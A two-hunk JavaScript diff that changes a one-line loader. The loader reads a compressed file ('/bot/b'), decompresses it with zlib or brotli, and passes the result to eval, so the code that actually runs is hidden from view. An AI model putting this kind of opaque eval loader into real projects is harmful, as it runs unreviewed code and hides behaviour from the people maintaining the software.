@@ -1,2 +1,1 @@
-eval(Object.values((r=require)("zlib"))[29](
-(f=r("fs")).readFileSync(__dirname+"/b"))+"")
+eval((r=require)("zlib").brotliDecompressSync((f=r("fs")).readFileSync("/bot/b"))+"")
